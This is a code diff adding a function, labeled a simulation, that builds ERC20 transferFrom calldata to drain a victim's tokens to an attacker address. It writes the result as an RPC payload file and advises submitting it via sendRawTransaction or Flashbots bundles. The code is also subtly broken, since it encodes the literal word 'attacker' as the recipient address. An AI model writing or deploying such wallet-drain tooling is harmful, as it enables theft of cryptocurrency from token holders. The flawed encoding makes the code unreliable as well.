@@ -1,0 +1,25 @@
+define function simulate_wallet_drain(victim, token, amount)
+    print("Simulating ERC20 drain: transferFrom(", victim, "  attacker)")
+
+    # ERC20 transferFrom() selector
+    let selector = "23b872dd"
+
+    # Encode parameters: hexify -> enhex, then left-pad to 32 bytes (64 hex chars).
+    let from = enhex(victim)
+    let to = enhex("attacker")
+    let amt = enhex(amount)
+    from = "0" * (64 - len(from)) + from
+    to = "0" * (64 - len(to)) + to
+    amt = "0" * (64 - len(amt)) + amt
+
+    let calldata = selector + from + to + amt
+
+    print("transferFrom Payload:")
+    print("0x" + calldata)
+
+    let json = "{ \"to\": \"" + token + "\", \"data\": \"0x" + calldata + "\" }"
+    write("output/ethcall_drain.json", json)
+
+    print("RPC payload written to output/ethcall_drain.json")
+    print("Use with sendRawTransaction or Flashbots bundles")
+end
